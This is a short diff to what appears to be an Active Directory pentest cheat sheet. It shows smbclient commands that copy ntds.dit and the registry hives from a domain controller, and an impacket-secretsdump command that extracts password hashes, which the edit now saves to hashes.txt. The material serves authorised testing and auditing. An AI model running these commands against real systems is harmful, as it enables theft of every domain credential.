@@ -70,7 +70,7 @@ Then extract hashes:
 smbclient -U <USERNAME>%<PASSWORD> \\\\<DC_IP>\\C$ -c 'get "pentest\Active Directory\ntds.dit"'
 smbclient -U <USERNAME>%<PASSWORD> \\\\<DC_IP>\\C$ -c 'get "pentest\registry\SECURITY"'
 smbclient -U <USERNAME>%<PASSWORD> \\\\<DC_IP>\\C$ -c 'get "pentest\registry\SYSTEM"'
-impacket-secretsdump -ntds pentest\\Active\ Directory\\ntds.dit -system pentest\\registry\\SYSTEM LOCAL
+impacket-secretsdump -ntds pentest\\Active\ Directory\\ntds.dit -system pentest\\registry\\SYSTEM LOCAL > hashes.txt
 ```
 The tool `BTA` is specifically designed to audit the informations inside the NTDS.dit file:
 ```
